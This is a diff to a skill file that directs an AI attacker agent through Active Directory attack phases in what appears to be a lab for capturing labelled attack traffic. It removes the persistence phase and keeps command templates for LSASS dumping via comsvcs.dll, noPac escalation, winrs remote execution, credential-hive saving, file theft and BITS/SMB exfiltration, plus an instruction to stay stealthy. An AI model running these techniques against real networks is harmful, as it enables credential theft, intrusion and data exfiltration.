@@ -1,6 +1,6 @@
 ---
 name: ad-attack
-description: Shared Active Directory attack runtime for an attacker agent on a domain-joined Windows host. Holds state.json, changes.json, capture/state scripts, and the mandatory execution protocol (pre-flight, capture brackets, write-back, rollback, and the per-task display-filter file). Do not invoke this skill for a technique. Use the phase skill named in the task (ad-discovery, ad-credential, ad-privesc, ad-lateral, ad-collection, ad-steal, ad-exfil, ad-persistence).
+description: Shared Active Directory attack runtime for an attacker agent on a domain-joined Windows host. Holds state.json, changes.json, capture/state scripts, and the mandatory execution protocol (pre-flight, capture brackets, write-back, rollback, and the per-task display-filter file). Do not invoke this skill for a technique. Use the phase skill named in the task (ad-discovery, ad-credential, ad-privesc, ad-lateral, ad-collection, ad-steal, ad-exfil).
 ---
 
 # AD Attack Runtime
@@ -9,21 +9,22 @@ description: Shared Active Directory attack runtime for an attacker agent on a d
 
 This is the **shared runtime** for attacker phase skills. It does not contain a technique catalog. Load the phase skill named in the dispatched task:
 
-| Technique prefix | Skill |
-|------------------|-------|
-| `discovery.*` | `ad-discovery` |
-| `credential.*` | `ad-credential` |
-| `privesc.*` | `ad-privesc` |
-| `lateral.*` | `ad-lateral` |
-| `collection.*` | `ad-collection` |
-| `steal.*` | `ad-steal` |
-| `exfil.*` | `ad-exfil` |
-| `persistence.*` | `ad-persistence` |
+| Technique prefix | Skill | Category |
+|------------------|-------|----------|
+| `discovery.*` | `ad-discovery` | Discovery |
+| `credential.*` | `ad-credential` | Credential Access |
+| `lateral.*` | `ad-lateral` | Lateral Movement |
+| `privesc.*` | `ad-privesc` | Privilege Escalation |
+| `collection.*` | `ad-collection` | Information Theft - Collection |
+| `steal.*` | `ad-steal` | Information Theft - File Theft |
+| `exfil.*` | `ad-exfil` | Information Theft - Exfiltration |
+
+Information Theft is one category with three sub-stages. `ad-attack` is the shared runtime, not a category. Persistence was retired; no `persistence.*` prefix exists.
 
 Always `cd` to this skill root (`~/.config/opencode/skills/ad-attack`) before `python scripts/...`. Attacks stay object-driven and stateful:
 
 - `state.json` is the single source of truth for every command parameter. It holds three knowledge partitions — `domain`, `hosts`, and `users` — plus runtime `tickets`, `files`, `techniques`, and `notes`.
-- `changes.json` is the operator rollback ledger: every technique that mutates the target AD (such as creating a user or machine account) must append one record. HolyFW does not revert the domain; the operator uses this file by hand.
+- `changes.json` is the operator rollback ledger: every technique that mutates the target AD (such as creating a user or machine account) must append one record. The file is append-only for audit; HolyFW does not revert the domain, and the operator uses this file by hand. Historical `persistence.*` records remain valid audit evidence.
 - Each technique id maps to exactly one command in the matching phase skill.
 - Every atomic action is bracketed by log capture. Live tshark is disabled. After the task, write a display-filter-only `{task_id}.txt`. Offline extract first slices the domain SPAN by the task time window, then applies that expression.
 
@@ -51,8 +52,7 @@ attacker/skills/
 ├── ad-lateral/SKILL.md
 ├── ad-collection/SKILL.md
 ├── ad-steal/SKILL.md
-├── ad-exfil/SKILL.md
-└── ad-persistence/SKILL.md
+└── ad-exfil/SKILL.md
 ```
 
 Log captures are written to `attacker/logs/YYYY-MM-DD/` when the scheduler sets `HOLYFW_ATTACKER_OUTPUT_DIR`. File names are `{task_id}_{technique-id}_{channel}.evtx`. The same directory receives `{task_id}.md` (transcript) and `{task_id}.txt` (display filter). Per-task pcaps are **not** written during the skill run — `attacker extract --date YYYY-MM-DD` slices the domain SPAN by the transcript time window, then applies `{task_id}.txt`. `config.json` `output_dir` is only the fallback for a manual skill run.
@@ -88,6 +88,8 @@ impacket is pure Python and runs natively on Windows; Kali is not required. Ever
 | `printerbug` | `printerbug.py` | `impacket-printerbug` |
 | `goldenPac` | `goldenPac.py` | `impacket-goldenPac` |
 
+`ticketer` remains installed for compatibility, but no current technique forges golden or silver tickets. Do not invoke it on your own.
+
 Additional tools used by the extended techniques:
 
 | Tool | Used by | Invocation (PATH-independent) |
@@ -97,10 +99,9 @@ Additional tools used by the extended techniques:
 | `noPac` | `privesc.nopac` | `python -m noPac <domain>/<user>:<pw> -dc-ip <dc> -dc-host <fqdn>`. If missing: `notes` + skip. |
 | `comsvcs.dll` (built-in) | `credential.lsass-dump` | `rundll32 C:\windows\system32\comsvcs.dll, MiniDump <pid> <out> full` |
 | `winrs` (built-in) | `lateral.exec-winrm`, `exfil.winrm` | `winrs -r:<fqdn> -u:<domain>\<user> -p:<pw> "cmd /c <cmd>"` |
-| `schtasks` (built-in) | `lateral.exec-schtasks`, `persistence.scheduled-task`, `privesc.schtask-system` | `schtasks /create ...` |
-| `sc` (built-in) | `persistence.service` | `sc create <name> binPath= "<cmd>" start= auto` (via remote shell) |
-| `reg` (built-in) | `persistence.run-key`, `credential.cached-logon` | `reg add` / `reg save` (local or via remote shell) |
-| `bitsadmin` / `Start-BitsTransfer` | `persistence.bits-job`, `exfil.bits` | `bitsadmin /create ...` or `Start-BitsTransfer` |
+| `schtasks` (built-in) | `lateral.exec-schtasks`, `privesc.schtask-system` | `schtasks /create ...` |
+| `reg` (built-in) | `credential.cached-logon` | `reg save` (local or via remote shell) |
+| `bitsadmin` / `Start-BitsTransfer` | `exfil.bits` | `Start-BitsTransfer` |
 | `tar` / `Compress-Archive` (built-in) | `collection.archive` | `tar -cf ...` or `powershell -c "Compress-Archive ..."` |
 | `pypykatz` / `mimikatz` (offline) | `credential.lsass-dump` parse | operator step, not an attack action |
 
@@ -303,7 +304,7 @@ A single-host port scan keeps one destination:
 (ip.src == <attacker-ip> && ip.dst == <target-ip>) && (tcp.flags.syn == 1 && tcp.flags.ack == 0)
 ```
 
-**No packets.** Orientation, local-groups, archive, a purely local persistence change, and any technique that failed before it sent traffic:
+**No packets.** Orientation, local-groups, archive, and any technique that failed before it sent traffic:
 
 ```
 frame.number == 0
@@ -462,7 +463,7 @@ Field notes:
 - `logon_hosts` lists hosts where this account has been observed logging on.
 - `groups` lists security groups the account belongs to.
 - `spns` lists SPNs registered to this service account.
-- `is_machine_account` marks a computer account (ends with `$`, created by `persistence.add-computer`).
+- `is_machine_account` marks a computer account (ends with `$`).
 
 ### 4. Wordlists — `wordlists`
 
@@ -482,7 +483,6 @@ Attacker-owned/decided values that are not discovered facts:
 
 | Field | Meaning |
 |-------|---------|
-| `machine_account.name` / `password` | The machine account name (ends with `$`) and password created by `persistence.add-computer` |
 | `tools_dir` | Local directory that holds attacker tools (relative to the skill root or absolute) |
 | `tools[]` | Local benign payload filenames used by `lateral.tool-transfer`. The lab seed creates `lab-payload-1m.bin`, `lab-payload-20m.bin`, and `lab-payload-64m.bin`. |
 | `goal` | Long-term campaign objective used by the planner. |
@@ -493,14 +493,14 @@ Attacker-owned/decided values that are not discovered facts:
 
 ### 6. Runtime sections
 
-- `tickets.tgt[]` / `service[]` / `golden[]` / `silver[]`: ticket cache files produced or forged during the campaign. Every entry carries `principal` (the user to authenticate as) and `ccache_file`; `service[]`/`silver[]` additionally carry `spn`, and `service[]` also keeps `impersonated_user` as a semantic label.
+- `tickets.tgt[]` / `service[]` / `golden[]` / `silver[]`: ticket cache files. Every entry carries `principal` (the user to authenticate as) and `ccache_file`; `service[]`/`silver[]` additionally carry `spn`, and `service[]` also keeps `impersonated_user` as a semantic label. The `golden[]` and `silver[]` arrays are legacy compatibility slots; no current technique forges those tickets, but `lateral.pass-the-ticket` may still consume historical entries.
 - `files[]`: interesting files discovered on hosts. Item shape: `{"path": "...", "description": "...", "stale": false, "updated_at": "..."}`.
 - `techniques`: per-technique status and last result (keyed by technique id).
 - `notes[]`: free-form observations. Item shape: `{"text": "..."}`.
 
 ### 7. Environment-change ledger — `changes.json`
 
-Whenever a technique **creates or alters an object in the target domain** (not local tickets, pcaps, or `state.json` itself), append one record after the action succeeds. Do not revert the domain from this skill.
+Whenever a technique **creates or alters an object in the target domain** (not local tickets, pcaps, or `state.json` itself), append one record after the action succeeds. The ledger is append-only for audit: do not rewrite historical records when a technique is retired, and do not revert the domain from this skill.
 
 ```
 python scripts/changes.py add '{"kind": "<kind>", "technique_id": "<technique-id>", "target": "<account-or-object>", "summary": "<what changed>", "reversal": "<operator command to undo>"}'
@@ -520,7 +520,7 @@ Task text names a **phase skill**, not `ad-attack`:
 Use the <phase-skill> skill: using the <field> of <object>, execute <technique-id> against <target-ref>.
 ```
 
-`<phase-skill>` is `ad-discovery`, `ad-credential`, `ad-privesc`, `ad-lateral`, `ad-collection`, `ad-steal`, `ad-exfil`, or `ad-persistence` according to the technique id prefix.
+`<phase-skill>` is `ad-discovery`, `ad-credential`, `ad-privesc`, `ad-lateral`, `ad-collection`, `ad-steal`, or `ad-exfil` according to the technique id prefix.
 
 Reference grammar:
 
@@ -541,7 +541,6 @@ Use the ad-lateral skill: using the ntlm_hash of user svc_backup, execute latera
 Use the ad-collection skill: using the password of user alice, execute collection.share-download against host 172.16.24.11.
 Use the ad-steal skill: using the password of user hr, execute steal.smb against host 172.16.24.21 path C:\Users\hr\Desktop\role_private_files.
 Use the ad-exfil skill: using the files of campaign, execute exfil.smb against host 172.16.24.11.
-Use the ad-persistence skill: using the ntlm_hash of user krbtgt, execute persistence.golden-ticket against domain.
 ```
 
 The only parameters that may originate outside `state.json` are the intent clause (`query`, `path`, or `tool`) and a single candidate password for spraying (the user/password wordlist paths themselves come from `wordlists`). A download `path` must already be listed in that host's `discovered_files`.
@@ -581,6 +580,5 @@ Common stale cases:
 | Share list changed / share gone | `hosts[n].shares` | `discovery.share-enum` |
 | Group membership changed | `users[n].groups` / `domain.groups[n]` | `discovery.group-enum` |
 | GPP credential rejected | `users[n]` | `credential.gpp-password` |
-| Machine account no longer valid | `users[n]` (machine account) | `persistence.add-computer` |
 
 Do not retry the same failing command more than once; diagnose staleness and re-collect instead. Keep the whole campaign low-volume and stealthy.
